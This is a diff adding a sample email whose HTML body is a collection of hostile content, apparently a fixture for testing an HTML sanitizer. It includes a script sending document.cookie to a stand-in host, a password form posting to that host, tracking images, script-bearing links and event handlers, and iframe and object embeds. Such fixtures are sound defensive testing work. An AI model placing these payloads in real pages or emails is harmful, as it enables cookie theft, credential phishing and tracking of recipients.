@@ -1,0 +1,25 @@
+From: "Ada Lovelace" <ada@example.org>
+To: abcdefghijklmnopqrst@in.example.org
+Subject: Hostile HTML
+Date: Tue, 01 Dec 2026 09:30:00 +0000
+Message-ID: <hostile-html@example.org>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head><style>body { background: url(https://tracker.example.net/bg.png) }</style>
+<script>fetch('https://evil.example.net/steal?c=' + document.cookie)</script></head>
+<body onload="alert(1)">
+<!-- a comment with a secret -->
+<p onclick="alert(2)" style="background-image:url(https://tracker.example.net/p.png)">Visible paragraph.</p>
+<a href="javascript:alert(3)">script link</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCg0KTwvc2NyaXB0Pg==">data link</a>
+<a href="vbscript:msgbox(5)">vb link</a>
+<a href="https://example.org/ok">safe link</a>
+<a href="mailto:ada@example.org">mail link</a>
+<a href="relative/page.html">relative link</a>
+<form action="https://evil.example.net/phish"><label>Password</label><input type="password" name="p"><button>Log in</button></form>
+<iframe src="https://evil.example.net/frame"></iframe>
+<object data="https://evil.example.net/x.swf"></object>
+<svg onload="alert(6)"><image href="https://tracker.example.net/svg.png"/></svg>
+<script>alert(7)</script>
+</body></html>
